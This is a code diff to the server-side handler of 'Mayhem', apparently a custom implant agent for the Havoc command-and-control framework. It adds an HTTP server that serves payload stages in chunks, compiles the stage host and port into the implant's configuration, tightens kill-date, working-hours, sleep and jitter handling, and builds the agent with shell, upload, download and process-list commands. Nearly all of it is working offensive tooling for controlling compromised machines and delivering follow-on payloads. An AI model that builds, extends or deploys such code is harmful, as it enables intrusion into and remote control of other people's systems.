@@ -1,6 +1,8 @@
 import os
 from base64 import b64decode, b64encode
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from struct import pack
+from threading import Thread
 
 from dotenv import load_dotenv
 
@@ -35,6 +37,79 @@ def _int_or(value, default):
         return int(str(value).strip())
     except (TypeError, ValueError):
         return default
+
+def _host_or(value, default):
+    text = "".join(ch for ch in str(value or "").strip() if ch.isalnum() or ch in ".-_:")
+    return text or default
+
+def _killdate_or(value):
+    text = str(value or "").strip()
+    if not text or text == "0":
+        return 0
+    digits = text.replace("-", "")
+    if len(digits) != 8 or not digits.isdigit():
+        return 0
+    year = int(digits[:4])
+    month = int(digits[4:6])
+    day = int(digits[6:])
+    if year < 1970 or month < 1 or month > 12 or day < 1 or day > 31:
+        return 0
+    return year * 10000 + month * 100 + day
+
+def _hour_or(value):
+    text = str(value or "").strip()
+    if not text:
+        return 0
+    if ":" in text:
+        text = text.split(":", 1)[0]
+    hour = _int_or(text, -1)
+    if hour < 0 or hour > 24:
+        return 0
+    return hour
+
+STAGE_DIR = os.path.join( os.path.dirname( os.path.abspath( __file__ ) ), "stages" )
+STAGE_CHUNK = 65536
+
+class StageHandler(BaseHTTPRequestHandler):
+    def do_GET(self):
+        parts = self.path.lstrip("/").rsplit("/", 1)
+        if len(parts) != 2 or not parts[1].isdigit():
+            self.send_response(404)
+            self.end_headers()
+            return
+        name = os.path.basename(parts[0])
+        path = os.path.join(STAGE_DIR, name)
+        if not name or not os.path.isfile(path):
+            self.send_response(404)
+            self.end_headers()
+            return
+        idx = int(parts[1])
+        with open(path, "rb") as f:
+            f.seek(idx * STAGE_CHUNK)
+            data = f.read(STAGE_CHUNK)
+        if not data:
+            self.send_response(404)
+            self.end_headers()
+            return
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def log_message(self, format, *args):
+        return
+
+def start_stage_server():
+    port = _int_or(os.environ.get("stage_port", "8081"), 8081)
+    if port <= 0:
+        return
+    try:
+        server = ThreadingHTTPServer(("0.0.0.0", port), StageHandler)
+    except OSError as e:
+        print(f"[!] stage server failed: {e}")
+        return
+    Thread(target=server.serve_forever, daemon=True).start()
+    print(f"[*] stage server on port {port}")
 
 class MayhemShell(Command):
     Name        = "shell"
@@ -284,9 +359,12 @@ class MayhemStage(Command):
     CommandId   = COMMAND_STAGE
 
     def job_generate(self, arguments: dict) -> bytes:
+        path = str(arguments.get("path", ""))
+        if not path.startswith("/"):
+            path = "/" + path
         packer = Packer()
         packer.add_int(self.CommandId)
-        packer.add_data(arguments.get("path", ""))
+        packer.add_data(path)
         return packer.get_buffer()
 
 class Mayhem(AgentType):
@@ -305,6 +383,8 @@ class Mayhem(AgentType):
         "KillDate": "0",
         "WorkStart": "0",
         "WorkEnd": "0",
+        "StageHost": "",
+        "StagePort": "8081",
     }
     Commands = [
         MayhemShell(), MayhemUpload(), MayhemDownload(), MayhemProcList(),
@@ -324,13 +404,15 @@ class Mayhem(AgentType):
         cfg = config.get( 'Config', {} ) or {}
         if not isinstance( cfg, dict ):
             cfg = {}
-        host = str( cfg.get( 'Host', '192.168.203.129' ) ).replace( '"', '' )
-        port = _int_or( cfg.get( 'Port', 8080 ), 8080 )
-        sleep = _int_or( cfg.get( 'Sleep', 10 ), 10 )
-        jitter = _int_or( cfg.get( 'Jitter', 0 ), 0 )
-        killdate = _int_or( cfg.get( 'KillDate', 0 ), 0 )
-        work_start = _int_or( cfg.get( 'WorkStart', 0 ), 0 )
-        work_end = _int_or( cfg.get( 'WorkEnd', 0 ), 0 )
+        host = _host_or( cfg.get( 'Host', '192.168.203.129' ), '192.168.203.129' )
+        stage_host = _host_or( cfg.get( 'StageHost', '' ) or host, host )
+        port = min( max( _int_or( cfg.get( 'Port', 8080 ), 8080 ), 1 ), 65535 )
+        stage_port = min( max( _int_or( cfg.get( 'StagePort', 8081 ), 8081 ), 0 ), 65535 )
+        sleep = min( max( _int_or( cfg.get( 'Sleep', 10 ), 10 ), 1 ), 86400 )
+        jitter = min( max( _int_or( cfg.get( 'Jitter', 0 ), 0 ), 0 ), 100 )
+        killdate = _killdate_or( cfg.get( 'KillDate', 0 ) )
+        work_start = _hour_or( cfg.get( 'WorkStart', 0 ) )
+        work_end = _hour_or( cfg.get( 'WorkEnd', 0 ) )
 
         with open( "Agent/Config.h", "w" ) as f:
             f.write( "#ifndef CONFIG_H\n" )
@@ -341,7 +423,9 @@ class Mayhem(AgentType):
             f.write( f"#define CONFIG_JITTER            {jitter}\n" )
             f.write( f"#define CONFIG_KILLDATE          {killdate}\n" )
             f.write( f"#define CONFIG_WORK_START        {work_start}\n" )
-            f.write( f"#define CONFIG_WORK_END          {work_end}\n\n" )
+            f.write( f"#define CONFIG_WORK_END          {work_end}\n" )
+            f.write( f'#define CONFIG_STAGE_HOST        L"{stage_host}"\n' )
+            f.write( f"#define CONFIG_STAGE_PORT        {stage_port}\n\n" )
             f.write( "#endif\n" )
 
         rc = os.system("cd Agent && cmake . && make")
@@ -485,6 +569,7 @@ def main():
             "    Copy .env.example to .env and fill it in."
         )
 
+    start_stage_server()
     service = HavocService(endpoint=endpoint, password=password)
     service.register_agent(Mayhem())
 
